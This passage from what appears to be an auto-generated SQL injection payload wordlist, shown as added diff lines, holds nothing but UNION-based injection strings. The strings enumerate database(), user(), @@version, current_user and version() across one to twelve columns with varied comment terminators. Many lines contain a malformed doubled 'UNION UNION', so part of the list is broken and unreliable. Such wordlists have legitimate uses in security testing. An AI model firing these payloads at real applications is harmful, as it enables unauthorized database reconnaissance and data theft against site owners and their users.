+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database()
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database()--
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database()#
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database()/*
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database()
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database(), database()--
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database(), database()#
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database(), database()/*
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database(), database()
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database(), database(), database()--
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database(), database(), database()#
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database(), database(), database()/*
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database(), database(), database()
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database(), database(), database(), database()--
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database(), database(), database(), database()#
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database(), database(), database(), database()/*
+")UNION SELECT database(), database(), database(), database(), database(), database(), database(), database(), database(), database(), database(), database()
+")UNION SELECT user()--
+")UNION SELECT user()#
+")UNION SELECT user()/*
+")UNION SELECT user()
+")UNION SELECT user(), user()--
+")UNION SELECT user(), user()#
+")UNION SELECT user(), user()/*
+")UNION SELECT user(), user()
+")UNION SELECT user(), user(), user()--
+")UNION SELECT user(), user(), user()#
+")UNION SELECT user(), user(), user()/*
+")UNION SELECT user(), user(), user()
+")UNION SELECT user(), user(), user(), user()--
+")UNION SELECT user(), user(), user(), user()#
+")UNION SELECT user(), user(), user(), user()/*
+")UNION SELECT user(), user(), user(), user()
+")UNION SELECT user(), user(), user(), user(), user()--
+")UNION SELECT user(), user(), user(), user(), user()#
+")UNION SELECT user(), user(), user(), user(), user()/*
+")UNION SELECT user(), user(), user(), user(), user()
+")UNION SELECT user(), user(), user(), user(), user(), user()--
+")UNION SELECT user(), user(), user(), user(), user(), user()#
+")UNION SELECT user(), user(), user(), user(), user(), user()/*
+")UNION SELECT user(), user(), user(), user(), user(), user()
+")UNION SELECT user(), user(), user(), user(), user(), user(), user()--
+")UNION SELECT user(), user(), user(), user(), user(), user(), user()#
+")UNION SELECT user(), user(), user(), user(), user(), user(), user()/*
+")UNION SELECT user(), user(), user(), user(), user(), user(), user()
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user()--
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user()#
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user()/*
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user()
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user()--
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user()#
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user()/*
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user()
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user(), user()--
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user(), user()#
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user(), user()/*
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user(), user()
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user(), user(), user()--
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user(), user(), user()#
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user(), user(), user()/*
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user(), user(), user()
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user(), user(), user(), user()--
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user(), user(), user(), user()#
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user(), user(), user(), user()/*
+")UNION SELECT user(), user(), user(), user(), user(), user(), user(), user(), user(), user(), user(), user()
+")UNION SELECT @@version--
+")UNION SELECT @@version#
+")UNION SELECT @@version/*
+")UNION SELECT @@version
+")UNION SELECT @@version, @@version--
+")UNION SELECT @@version, @@version#
+")UNION SELECT @@version, @@version/*
+")UNION SELECT @@version, @@version
+")UNION SELECT @@version, @@version, @@version--
+")UNION SELECT @@version, @@version, @@version#
+")UNION SELECT @@version, @@version, @@version/*
+")UNION SELECT @@version, @@version, @@version
+")UNION SELECT @@version, @@version, @@version, @@version--
+")UNION SELECT @@version, @@version, @@version, @@version#
+")UNION SELECT @@version, @@version, @@version, @@version/*
+")UNION SELECT @@version, @@version, @@version, @@version
+")UNION SELECT @@version, @@version, @@version, @@version, @@version--
+")UNION SELECT @@version, @@version, @@version, @@version, @@version#
+")UNION SELECT @@version, @@version, @@version, @@version, @@version/*
+")UNION SELECT @@version, @@version, @@version, @@version, @@version
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version--
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version#
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version/*
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version--
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version#
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version/*
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version--
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version#
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version/*
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version--
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version#
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version/*
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version--
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version#
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version/*
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version--
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version#
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version/*
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version--
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version#
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version/*
+")UNION SELECT @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version, @@version
+")UNION SELECT current_user--
+")UNION SELECT current_user#
+")UNION SELECT current_user/*
+")UNION SELECT current_user
+")UNION SELECT current_user, current_user--
+")UNION SELECT current_user, current_user#
+")UNION SELECT current_user, current_user/*
+")UNION SELECT current_user, current_user
+")UNION SELECT current_user, current_user, current_user--
+")UNION SELECT current_user, current_user, current_user#
+")UNION SELECT current_user, current_user, current_user/*
+")UNION SELECT current_user, current_user, current_user
+")UNION SELECT current_user, current_user, current_user, current_user--
+")UNION SELECT current_user, current_user, current_user, current_user#
+")UNION SELECT current_user, current_user, current_user, current_user/*
+")UNION SELECT current_user, current_user, current_user, current_user
+")UNION SELECT current_user, current_user, current_user, current_user, current_user--
+")UNION SELECT current_user, current_user, current_user, current_user, current_user#
+")UNION SELECT current_user, current_user, current_user, current_user, current_user/*
+")UNION SELECT current_user, current_user, current_user, current_user, current_user
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user--
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user#
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user/*
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user--
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user#
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user/*
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user--
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user#
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user/*
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user--
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user#
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user/*
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user--
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user#
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user/*
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user--
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user#
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user/*
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user--
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user#
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user/*
+")UNION SELECT current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user, current_user
+' OR '1'='1' UNION UNION SELECT NULL--
+' OR '1'='1' UNION UNION SELECT NULL#
+' OR '1'='1' UNION UNION SELECT NULL/*
+' OR '1'='1' UNION UNION SELECT NULL
+' OR '1'='1' UNION UNION SELECT NULL, NULL--
+' OR '1'='1' UNION UNION SELECT NULL, NULL#
+' OR '1'='1' UNION UNION SELECT NULL, NULL/*
+' OR '1'='1' UNION UNION SELECT NULL, NULL
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL--
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL#
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL/*
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL--
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL#
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL/*
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL--
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL#
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL/*
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL--
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL#
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL/*
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL--
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL#
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL/*
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL--
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL#
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL/*
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL--
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL#
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL/*
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL--
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL#
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL/*
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL--
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL#
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL/*
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL--
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL#
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL/*
+' OR '1'='1' UNION UNION SELECT NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL, NULL
+' OR '1'='1' UNION UNION SELECT 1--
+' OR '1'='1' UNION UNION SELECT 1#
+' OR '1'='1' UNION UNION SELECT 1/*
+' OR '1'='1' UNION UNION SELECT 1
+' OR '1'='1' UNION UNION SELECT 1, 1--
+' OR '1'='1' UNION UNION SELECT 1, 1#
+' OR '1'='1' UNION UNION SELECT 1, 1/*
+' OR '1'='1' UNION UNION SELECT 1, 1
+' OR '1'='1' UNION UNION SELECT 1, 1, 1--
+' OR '1'='1' UNION UNION SELECT 1, 1, 1#
+' OR '1'='1' UNION UNION SELECT 1, 1, 1/*
+' OR '1'='1' UNION UNION SELECT 1, 1, 1
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1--
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1#
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1/*
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1--
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1#
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1/*
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1--
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1#
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1/*
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1--
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1#
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1/*
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1--
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1#
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1/*
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1--
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1#
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1/*
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1, 1--
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1, 1#
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1, 1/*
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1, 1
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1--
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1#
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1/*
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1--
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1#
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1/*
+' OR '1'='1' UNION UNION SELECT 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1
+' OR '1'='1' UNION UNION SELECT 'a'--
+' OR '1'='1' UNION UNION SELECT 'a'#
+' OR '1'='1' UNION UNION SELECT 'a'/*
+' OR '1'='1' UNION UNION SELECT 'a'
+' OR '1'='1' UNION UNION SELECT 'a', 'a'--
+' OR '1'='1' UNION UNION SELECT 'a', 'a'#
+' OR '1'='1' UNION UNION SELECT 'a', 'a'/*
+' OR '1'='1' UNION UNION SELECT 'a', 'a'
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a'--
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a'#
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a'/*
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a'
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a'--
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a'#
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a'/*
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a'
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a'--
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a'#
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a'/*
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a'
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a'--
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a'#
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a'/*
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a'
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a'--
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a'#
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a'/*
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a'
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'--
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'#
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'/*
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'--
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'#
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'/*
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'--
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'#
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'/*
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'--
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'#
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'/*
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'--
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'#
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'/*
+' OR '1'='1' UNION UNION SELECT 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a', 'a'
+' OR '1'='1' UNION UNION SELECT version()--
+' OR '1'='1' UNION UNION SELECT version()#
+' OR '1'='1' UNION UNION SELECT version()/*
+' OR '1'='1' UNION UNION SELECT version()
+' OR '1'='1' UNION UNION SELECT version(), version()--
+' OR '1'='1' UNION UNION SELECT version(), version()#
+' OR '1'='1' UNION UNION SELECT version(), version()/*
+' OR '1'='1' UNION UNION SELECT version(), version()
+' OR '1'='1' UNION UNION SELECT version(), version(), version()--
+' OR '1'='1' UNION UNION SELECT version(), version(), version()#
+' OR '1'='1' UNION UNION SELECT version(), version(), version()/*
+' OR '1'='1' UNION UNION SELECT version(), version(), version()
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version()--
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version()#
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version()/*
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version()
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version()--
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version()#
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version()/*
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version()
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version()--
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version()#
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version()/*
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version()
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version()--
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version()#
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version()/*
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version()
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version()--
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version()#
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version()/*
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version()
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version()--
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version()#
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version()/*
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version()
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version(), version()--
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version(), version()#
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version(), version()/*
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version(), version()
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version(), version(), version()--
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version(), version(), version()#
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version(), version(), version()/*
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version(), version(), version()
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version(), version(), version(), version()--
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version(), version(), version(), version()#
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version(), version(), version(), version()/*
+' OR '1'='1' UNION UNION SELECT version(), version(), version(), version(), version(), version(), version(), version(), version(), version(), version(), version()
+' OR '1'='1' UNION UNION SELECT database()--
+' OR '1'='1' UNION UNION SELECT database()#
+' OR '1'='1' UNION UNION SELECT database()/*
+' OR '1'='1' UNION UNION SELECT database()
+' OR '1'='1' UNION UNION SELECT database(), database()--
+' OR '1'='1' UNION UNION SELECT database(), database()#
+' OR '1'='1' UNION UNION SELECT database(), database()/*
+' OR '1'='1' UNION UNION SELECT database(), database()
+' OR '1'='1' UNION UNION SELECT database(), database(), database()--
+' OR '1'='1' UNION UNION SELECT database(), database(), database()#
+' OR '1'='1' UNION UNION SELECT database(), database(), database()/*
+' OR '1'='1' UNION UNION SELECT database(), database(), database()
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database()--
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database()#
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database()/*
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database()
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database()--
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database()#
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database()/*
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database()
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database(), database()--
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database(), database()#
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database(), database()/*
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database(), database()
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database(), database(), database()--
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database(), database(), database()#
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database(), database(), database()/*
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database(), database(), database()
+' OR '1'='1' UNION UNION SELECT database(), database(), database(), database(), database(), database(), database(), database()--
